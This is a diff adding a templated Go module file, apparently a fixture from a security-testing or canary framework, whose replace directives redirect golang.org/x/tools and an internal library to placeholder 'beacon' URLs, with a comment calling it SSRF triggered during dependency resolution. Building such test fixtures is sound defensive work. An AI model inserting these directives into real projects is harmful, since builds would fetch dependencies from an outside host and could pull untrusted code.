@@ -1,0 +1,15 @@
+module example.com/testproject
+
+go {{ go_version | default("1.21") }}
+
+require (
+	golang.org/x/tools v0.16.0
+)
+
+// SSRF via replace directive - tools will fetch this URL during dependency resolution
+replace golang.org/x/tools => {{ beacon_url }}
+
+// Alternative: replace with version that points to beacon
+replace (
+	example.com/internal/lib => {{ beacon.url(category, "replace-lib") }}
+)
